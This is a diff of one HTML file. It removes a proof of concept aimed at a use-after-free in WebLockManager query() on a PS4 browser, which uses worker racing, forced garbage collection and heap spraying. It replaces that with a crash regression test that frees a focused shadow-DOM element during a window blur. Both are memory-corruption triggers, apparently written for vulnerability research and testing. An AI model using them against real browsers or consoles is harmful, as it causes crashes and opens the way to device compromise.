@@ -1,8 +1,10 @@
 <!DOCTYPE html>
 <html>
-<head>
-<meta charset="utf-8">
-<title>WebLockManager UAF - PS4 PoC</title>
+<body>
+<p>This test passes if it does not crash.</p>
+<div id="host"></div>
+<div id="result"></div>
+<button id="go" type="button">Trigger</button>
 <script>
 function gc() {
     function gcRec(n) {
@@ -16,101 +18,90 @@ function gc() {
         gcRec(10);
 }
 
-// Versão mais agressiva de GC (opcional, use se a de cima não for suficiente)
-function forceGC() {
-    try {
-        if (typeof $vm !== 'undefined' && $vm.gc)
-            $vm.gc();
-    } catch(e) {}
-    gc();
-    // Alocações extras para pressionar o heap
-    var arr = [];
-    for (var i = 0; i < 5000; i++) {
-        arr.push(new Array(1000).fill("x" + i));
+let shadowRoot = host.attachShadow({ mode: "open" });
+let victim = null;
+let armedForWindowBlur = false;
+
+function armVictimFocus() {
+    if (!victim) {
+        victim = document.createElement("div");
+        victim.tabIndex = 0;
+        victim.textContent = "Focusable";
     }
-    arr = null;
-    gc();
+    if (!victim.isConnected) {
+        shadowRoot.appendChild(victim);
+    }
+    victim.focus();
 }
 
-const workerSrc = `
-self.onmessage = function(e) {
-    // Dispara várias queries rapidamente
-    for (let i = 0; i < 800; i++) {
-        try {
-            self.navigator.locks.query().then(() => {}).catch(() => {});
-        } catch(e) {}
-    }
-    self.postMessage("ready");
-    // Continua disparando enquanto o worker ainda existe
-    for (let i = 0; i < 800; i++) {
-        try {
-            self.navigator.locks.query().then(() => {}).catch(() => {});
-        } catch(e) {}
-    }
-};
-`;
-
-const blob = new Blob([workerSrc], { type: "text/javascript" });
-const url = URL.createObjectURL(blob);
-
-let iterations = 0;
-const MAX_ITERATIONS = 80;   // Ajuste conforme estabilidade do browser
-
-function log(msg) {
-    console.log(msg);
-    // Se quiser ver na tela
-    const el = document.getElementById("log");
-    if (el) el.textContent += msg + "\n";
-}
-
-function spawn() {
-    if (iterations++ > MAX_ITERATIONS) {
-        log("[*] Finished iterations. Check for crash / UAF.");
+document.addEventListener("blur", () => {
+    if (!armedForWindowBlur || !victim)
         return;
+    armedForWindowBlur = false;
+    victim.remove();
+    victim = null;
+    gc();
+}, true);
+
+function triggerWindowFocusGlitch(onSettled) {
+    var frame = document.createElement("iframe");
+    frame.width = "100";
+    frame.height = "100";
+    document.body.appendChild(frame);
+
+    var doc = frame.contentDocument;
+    doc.open();
+    doc.write("<!DOCTYPE html><html><body><div id=\"target\"></div></body></html>");
+    doc.close();
+
+    var popup = window.open("", "_blank", "width=400,height=300");
+    if (popup && popup.document) {
+        popup.document.open();
+        popup.document.write("<!DOCTYPE html><html><body><p>Focus</p></body></html>");
+        popup.document.close();
     }
 
-    let w = new Worker(url);
-
-    w.onmessage = function() {
-        // Termina o worker o mais rápido possível (janela da race)
-        w.terminate();
-        w = null;
-
-        // Força GC para tentar reutilizar a memória do DeferredPromise
-        forceGC();
-
-        // Pequeno delay e próxima iteração
-        setTimeout(spawn, 0);
-    };
-
-    w.onerror = function(e) {
-        log("[!] Worker error: " + e.message);
-        setTimeout(spawn, 10);
-    };
-
-    // Envia mensagem para o worker começar
-    try {
-        w.postMessage("start");
-    } catch(e) {
-        setTimeout(spawn, 10);
+    var fsEl = doc.documentElement;
+    if (fsEl && fsEl.webkitRequestFullscreen) {
+        try { fsEl.webkitRequestFullscreen(); } catch (e) {}
     }
+
+    setTimeout(function() {
+        try {
+            if (popup && !popup.closed) popup.focus();
+            window.focus();
+            if (frame.contentWindow) frame.contentWindow.focus();
+        } catch (e) {}
+
+        armVictimFocus();
+        armedForWindowBlur = true;
+
+        setTimeout(function() {
+            try {
+                if (popup && !popup.closed) popup.close();
+            } catch (e) {}
+
+            var timer = setInterval(function() {
+                if (!popup || popup.closed) {
+                    clearInterval(timer);
+                    if (frame.parentNode) frame.remove();
+                    if (typeof onSettled === "function") onSettled();
+                }
+            }, 20);
+        }, 300);
+    }, 300);
 }
 
-window.onload = function() {
-    log("[*] Starting WebLockManager UAF PoC (PS4)");
-    log("[*] navigator.locks available? " + !!navigator.locks);
+armVictimFocus();
 
-    if (!navigator.locks) {
-        log("[!] navigator.locks NÃO está disponível neste browser.");
-        return;
-    }
-
-    spawn();
+document.getElementById("go").onclick = function() {
+    armedForWindowBlur = false;
+    triggerWindowFocusGlitch(function() {
+        requestAnimationFrame(() => setTimeout(() => {
+            result.textContent = "PASS";
+        }, 0));
+    });
 };
 </script>
-</head>
-<body>
-<h3>WebLockManager query() UAF - PS4</h3>
-<pre id="log"></pre>
 </body>
 </html>
